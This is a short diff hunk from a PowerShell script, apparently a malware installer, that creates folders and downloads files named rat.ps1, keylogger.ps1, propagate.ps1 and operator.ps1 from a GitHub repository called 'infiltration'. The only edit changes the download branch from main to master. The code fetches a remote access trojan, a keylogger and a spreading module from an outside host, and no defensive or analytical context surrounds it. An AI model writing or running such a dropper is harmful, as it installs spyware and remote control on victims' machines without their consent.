@@ -14,7 +14,7 @@ New-Item -ItemType Directory -Path $dir -Force | Out-Null
 New-Item -ItemType Directory -Path $logDir -Force | Out-Null
 
 # Download files from GitHub
-$repo = "https://raw.githubusercontent.com/kzx01/infiltration/main"
+$repo = "https://raw.githubusercontent.com/kzx01/infiltration/master"
 $files = @("rat.ps1", "keylogger.ps1", "propagate.ps1", "config.json", "operator.ps1")
 foreach ($f in $files) {
     Invoke-WebRequest "$repo/$f" -OutFile "$dir\$f" -UseBasicParsing
